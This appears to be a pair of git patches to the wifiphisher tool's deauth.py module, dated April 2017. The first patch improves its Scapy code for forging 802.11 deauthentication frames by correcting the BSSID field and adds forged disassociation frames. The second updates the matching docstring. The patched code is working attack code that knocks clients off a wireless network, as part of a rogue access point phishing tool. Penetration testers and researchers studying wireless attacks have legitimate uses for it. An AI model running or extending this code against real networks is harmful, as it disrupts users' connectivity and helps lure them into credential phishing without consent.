@@ -1,0 +1,60 @@
+From ed7028096f2190f7e41ed61d3316442e60c7b1d4 Mon Sep 17 00:00:00 2001
+From: Anakin_Tung <Anakin_Tung@novatek.com.tw>
+Date: Thu, 20 Apr 2017 10:48:08 +0800
+Subject: [PATCH 1/2] add disassoc frame for deauth attack and fixed the
+ address3 not correctly set bug
+
+---
+ wifiphisher/common/deauth.py | 11 ++++++++---
+ 1 file changed, 8 insertions(+), 3 deletions(-)
+
+diff --git a/wifiphisher/common/deauth.py b/wifiphisher/common/deauth.py
+index d2afe837..dfdf61bf 100644
+--- a/wifiphisher/common/deauth.py
++++ b/wifiphisher/common/deauth.py
+@@ -59,11 +59,16 @@ def _craft_and_add_packet(self, sender, receiver):
+         :rtype: None
+         """
+ 
+-        packet = (dot11.RadioTap() / dot11.Dot11(type=0, subtype=12, \
+-                    addr1=receiver, addr2=sender, addr3=sender) \
++        deauth_packet = (dot11.RadioTap() / dot11.Dot11(type=0, subtype=12, \
++                    addr1=receiver, addr2=sender, addr3=self._ap_bssid) \
+                   / dot11.Dot11Deauth())
+ 
+-        self._deauthentication_packets.append(packet)
++        disassoc_packet = (dot11.RadioTap() / dot11.Dot11(type=0, subtype=10, \
++                    addr1=receiver, addr2=sender, addr3=self._ap_bssid) \
++                  / dot11.Dot11Disas())
++        
++        self._deauthentication_packets.append(disassoc_packet)
++        self._deauthentication_packets.append(deauth_packet)
+ 
+     def _process_packet(self, packet):
+         """
+
+From 37128ea5d86012c72c445b5d0a414c3dbe48cb52 Mon Sep 17 00:00:00 2001
+From: Anakin_Tung <Anakin_Tung@novatek.com.tw>
+Date: Thu, 20 Apr 2017 13:12:04 +0800
+Subject: [PATCH 2/2] modify the docstring of _craft_and_add_packet to the fit
+ the last commit which is for the mdk3 deauth attack
+
+---
+ wifiphisher/common/deauth.py | 4 ++--
+ 1 file changed, 2 insertions(+), 2 deletions(-)
+
+diff --git a/wifiphisher/common/deauth.py b/wifiphisher/common/deauth.py
+index dfdf61bf..06c36e30 100644
+--- a/wifiphisher/common/deauth.py
++++ b/wifiphisher/common/deauth.py
+@@ -46,8 +46,8 @@ def __init__(self, ap_bssid, jamming_interface):
+ 
+     def _craft_and_add_packet(self, sender, receiver):
+         """
+-        Craft a deauthentication packet and add it to the list of
+-        deauthentication packets
++        Craft a deauthentication and a disassociation packet and add
++        them to the list of deauthentication packets
+ 
+         :param self: A Deauthentication object
+         :param sender: The MAC address of the sender
